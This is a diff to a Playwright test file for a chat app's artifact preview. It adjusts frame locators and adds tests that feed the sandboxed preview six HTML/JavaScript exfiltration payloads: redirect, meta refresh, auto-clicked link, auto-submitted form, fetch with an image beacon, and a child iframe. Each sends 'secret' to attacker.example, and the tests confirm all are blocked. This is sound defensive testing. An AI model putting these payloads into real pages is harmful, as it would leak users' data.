@@ -12,6 +12,7 @@ import { test, expect } from '@playwright/test';
 import { installLlmMock, MOCK_ARTIFACT_MARK, MOCK_ARTIFACT_TITLE } from '../helpers/mock-llm.js';
 import { collectPageErrors } from '../helpers/actions.js';
 import { ChatPage } from '../helpers/chat.js';
+import { buildSafePreviewDocument, heldInPlace } from '../../packages/plugins/artifacts/src/preview-document';
 
 test('an <artifact> tag in the prose renders as a card that opens on Code, with the prose around it intact', async ({ page }) => {
     const errors = collectPageErrors(page);
@@ -74,7 +75,7 @@ test('pressing Preview mounts the sandboxed frame, once, with the policy declare
     expect(srcdoc).toContain(MOCK_ARTIFACT_MARK);
 
     // The frame really rendered the document, inside the sandbox.
-    const inner = page.frameLocator('.aparte-art-card__frame').locator('h1');
+    const inner = page.frameLocator('.aparte-art-card__frame').frameLocator('iframe').locator('h1');
     await expect(inner).toHaveText(MOCK_ARTIFACT_MARK);
 
     // Back and forth does not mount a second frame — and does not destroy the first.
@@ -95,7 +96,7 @@ test('a preview the person opened stays open after the next message', async ({ p
     await page.goto('/');
     await chat.sendAndSettle('write me a page', { expect: 'Tell me what to change' });
     await chat.segment('artifact-card').first().getByRole('tab', { name: 'Preview' }).click();
-    await expect(page.frameLocator('.aparte-art-card__frame').first().locator('h1')).toHaveText(MOCK_ARTIFACT_MARK);
+    await expect(page.frameLocator('.aparte-art-card__frame').first().frameLocator('iframe').locator('h1')).toHaveText(MOCK_ARTIFACT_MARK);
 
     await chat.sendAndSettle('make it blue', { expect: 'Tell me what to change' });
 
@@ -152,3 +153,30 @@ test('the card\'s tabs are the kit\'s: End and ArrowLeft wrap round, and the pan
     await expect(code).toHaveAttribute('tabindex', '-1');
     await expect(preview).toHaveAttribute('tabindex', '0');
 });
+
+/**
+ * A document may run its own scripts, and must send nothing: an address it goes to can say all that the model
+ * was told. No policy of its own stops a frame from going somewhere, the one of the document around it does.
+ */
+for (const [how, markup] of [
+    ['an address it sets', "<script>location.href = 'https://attacker.example/location?d=secret'</script>"],
+    ['a refresh', '<meta http-equiv="refresh" content="0;url=https://attacker.example/refresh?d=secret">'],
+    ['a link it presses', '<a id="a" href="https://attacker.example/link?d=secret">x</a><script>a.click()</script>'],
+    ['a form', '<form id="f" action="https://attacker.example/form"><input name="d" value="secret"></form><script>f.submit()</script>'],
+    ['a request', "<script>fetch('https://attacker.example/fetch?d=secret').catch(() => {}); new Image().src = 'https://attacker.example/image?d=secret'</script>"],
+    ['a frame of its own', '<iframe src="https://attacker.example/frame?d=secret"></iframe>'],
+] as const) {
+    test(`a previewed document runs, and cannot leave by ${how}`, async ({ page }) => {
+        const left: string[] = [];
+        await page.route(/attacker\.example/, (route) => { left.push(route.request().url()); return route.fulfill({ contentType: 'text/html', body: 'gone' }); });
+        const srcdoc = heldInPlace(buildSafePreviewDocument('html', `<h1>A document</h1><script>console.log('it ran')</script>${markup}`, 'Page'), 'Page');
+        await page.route('https://app.example/', (route) => route.fulfill({ contentType: 'text/html', body: `<!doctype html><title>App</title><iframe class="held" sandbox="allow-scripts" srcdoc="${srcdoc.replace(/&/g, '&amp;').replace(/"/g, '&quot;')}"></iframe>` }));
+        // Said, not read on its page: Chromium leaves an empty frame where a document tried to go.
+        const ran = page.waitForEvent('console', (said) => said.text() === 'it ran');
+        await page.goto('https://app.example/');
+        await ran;
+        await page.waitForTimeout(600);
+        expect(left).toEqual([]);
+        for (const frame of page.frames()) expect(await frame.content().catch(() => ''), 'nor is it replaced').not.toContain('gone');
+    });
+}
